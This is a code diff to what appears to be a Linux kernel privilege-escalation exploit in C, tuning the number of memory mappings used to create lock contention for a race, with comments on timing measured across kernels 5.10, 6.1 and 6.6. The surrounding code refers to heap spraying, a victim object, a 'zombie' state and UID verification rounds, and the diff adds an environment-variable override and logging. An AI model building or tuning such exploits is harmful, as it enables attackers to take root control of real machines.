@@ -74,7 +74,16 @@
 /* How many verified repair rounds the fake stage may spend before it settles
  * for an honest failure (child and parent count the same rounds in lock-step). */
 #define UID_VERIFY_ROUNDS 6
-#define VMA_COUNT 50000
+/* The lockers' mprotect range.  The hold it buys is the trigger's
+ * contention, not a correctness constant; 50,000 (195 MB, the PoC's value)
+ * was 10-35 ms per hold, and on 6.1 that stretched the plant's kill past the
+ * wait window.  Swept 2026-11-29 (external/port/timer-vma-sweep-2026-11-29/):
+ * every count from 500 to 50,000 landed on 5.10 core_state, 6.6 killable and
+ * 6.1 killable, with the plant's go->zombie falling with the hold.  2,000
+ * VMAs (8 MB) keeps a 4x margin over the tested floor.  TIMER_VMA_COUNT
+ * overrides it for a sweep on a new kernel. */
+#define VMA_COUNT_DEFAULT 2000
+static unsigned long g_vma_count = VMA_COUNT_DEFAULT;
 #define HELPER_STACK (1 << 20)
 #define LOCKERS 3
 #define PAGE 4096UL
@@ -1285,7 +1294,7 @@ static void prefill_timers(int n)
 
 static int prepare_fragmented_range(void)
 {
-    size_t len = (size_t)VMA_COUNT * PAGE;
+    size_t len = (size_t)g_vma_count * PAGE;
     int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
     void *base;
     if (fd < 0 || ftruncate(fd, PAGE))
@@ -1293,7 +1302,7 @@ static int prepare_fragmented_range(void)
     base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (base == MAP_FAILED)
         return -1;
-    for (unsigned long i = 0; i < VMA_COUNT; i++)
+    for (unsigned long i = 0; i < g_vma_count; i++)
     {
         void *want = (char *)base + i * PAGE;
         if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
@@ -2170,9 +2179,18 @@ static void run_plant(unsigned long long target, int tag, int mode,
             g_kill_dump = 1;
         if ((e = getenv("TIMER_STAGE_ATTEMPTS")))
             g_stage_attempts = atoi(e);
+        if ((e = getenv("TIMER_VMA_COUNT")))
+        {
+            unsigned long v = strtoul(e, NULL, 10);
+
+            if (v >= 256 && v <= 60000)
+                g_vma_count = v;
+        }
         if (g_stage_attempts < 1)
             g_stage_attempts = 1;
     }
+    logf("[+] vma range: %lu VMAs (%lu MB)\n", g_vma_count,
+         (g_vma_count * PAGE) >> 20);
     logf("[+] spray schedule: %s (pre=%d post=%d) main_on_victim=%d gate=%d idle=%d leader_away=%d kill_dump=%d\n",
          g_spray_early ? "early-continuous" : "after-zombie+free-event",
          g_spray_pre, g_spray_post, g_log_on_victim, g_gate_env, g_spray_idle,
